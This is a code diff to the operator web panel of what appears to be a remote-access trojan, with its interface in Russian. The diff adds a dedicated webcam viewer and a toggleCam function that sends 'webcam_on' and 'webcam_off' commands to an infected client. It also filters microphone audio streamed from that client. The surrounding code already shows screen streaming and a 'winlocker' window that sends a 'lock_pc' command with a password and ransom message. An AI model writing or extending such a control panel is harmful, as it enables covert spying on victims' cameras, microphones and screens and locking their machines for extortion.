@@ -207,7 +207,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <button class="btn-sm active" onclick="safeCmd('admin_on', this)">управление вкл</button>
       <button class="btn-sm" onclick="startMic(); this.classList.toggle('active')">микрофон выкл</button>
       <button class="btn-sm" onclick="safeCmd('sound_on', this)">звук пк выкл</button>
-      <button class="btn-sm" onclick="safeCmd('webcam_on', this)">вебка выкл</button>
+      <button class="btn-sm" onclick="toggleCam()">📷 Камера</button>
       <button class="btn-sm">-- fps</button>
       
       <button class="btn-sm" onclick="startStream()">старт</button>
@@ -242,6 +242,18 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 </div>
 
 <!-- WINDOWS -->
+
+<!-- WEBCAM WINDOW (Добавлено) -->
+<div class="win" id="win-cam" style="display:none; width: 640px; height: 480px;">
+  <div class="titlebar"><span class="t-text">Веб-камера</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000;">
+    <img id="camImg" style="width:100%; height:100%; object-fit:contain; display:none;">
+    <div id="camNoSignal" style="color:#555; font-family:monospace; text-align:center; margin-top:200px;">ожидание сигнала...</div>
+  </div>
+</div>
+
 <div class="win" id="win-users" style="display:none;">
   <div class="titlebar"><span class="t-text">User list</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -302,7 +314,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- Винлокер (по скрину) -->
+<!-- Винлокер -->
 <div class="win" id="win-locker" style="display:none;">
   <div class="titlebar"><span class="t-text">Винлокер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -948,7 +960,7 @@ function connectWs(){
 }
 
 function handleBlob(blob){
-  // Обработка кадров экрана
+  // 1. Кадр экрана
   if (currentClient && pendingFrameOwner[currentClient]) {
     delete pendingFrameOwner[currentClient];
     var url = URL.createObjectURL(blob);
@@ -962,21 +974,21 @@ function handleBlob(blob){
     return;
   }
 
-  // Обработка камеры
+  // 2. Кадр веб-камеры
   if (currentClient && pendingCamOwner[currentClient]) {
     delete pendingCamOwner[currentClient];
     var url = URL.createObjectURL(blob);
-    var img = $('screenImg'); // Используем тот же viewer для камеры
-    if (img) {
-      if (img.src && img.src.indexOf('blob:') === 0) URL.revokeObjectURL(img.src);
-      img.src = url;
-      img.style.display = 'block';
+    var camImg = $('camImg');
+    if (camImg) {
+      if (camImg.src && camImg.src.indexOf('blob:') === 0) URL.revokeObjectURL(camImg.src);
+      camImg.src = url;
+      camImg.style.display = 'block';
+      $('camNoSignal').style.display = 'none';
     }
-    var ns = $('noSignal'); if (ns) ns.style.display = 'none';
     return;
   }
   
-  // Обработка микрофона
+  // 3. Аудио с микрофона
   if (currentClient && pendingMicOwner[currentClient] && isMicPlaying && audioCtx) {
     delete pendingMicOwner[currentClient];
     blob.arrayBuffer().then(function(ab){
@@ -990,11 +1002,15 @@ function handleBlob(blob){
         var src = audioCtx.createBufferSource();
         src.buffer = buf;
         
-        // Убираем резкий треск (громкость 0.5)
+        var filter = audioCtx.createBiquadFilter();
+        filter.type = "lowpass";
+        filter.frequency.value = 3000;
+
         var gain = audioCtx.createGain();
-        gain.gain.value = 0.5;
+        gain.gain.value = 0.8;
         
-        src.connect(gain);
+        src.connect(filter);
+        filter.connect(gain);
         gain.connect(audioCtx.destination);
         src.start();
       } catch(e){ console.warn('audio decode', e); }
@@ -1058,8 +1074,20 @@ window.sendCmd = function(cmd, cid){
 window.sendLocker = function(){
   var pwd = $('lock_pass') ? $('lock_pass').value : '';
   var txt = $('lock_text') ? $('lock_text').value : 'Заблокировано';
-  // Используем разделитель ||| чтобы текст с пробелами не ломался
   sendCmd('lock_pc ' + pwd + '|||' + txt);
+};
+window.toggleCam = function() {
+    var win = $('win-cam');
+    if (win.style.display === 'none') {
+        win.style.display = 'flex';
+        win.style.top = '100px';
+        win.style.left = '100px';
+        bringToFront(win);
+        sendCmd('webcam_on');
+    } else {
+        win.style.display = 'none';
+        sendCmd('webcam_off');
+    }
 };
 window.startStream = function(){
   if (!currentClient) { console.warn('startStream: клиент не выбран'); return; }
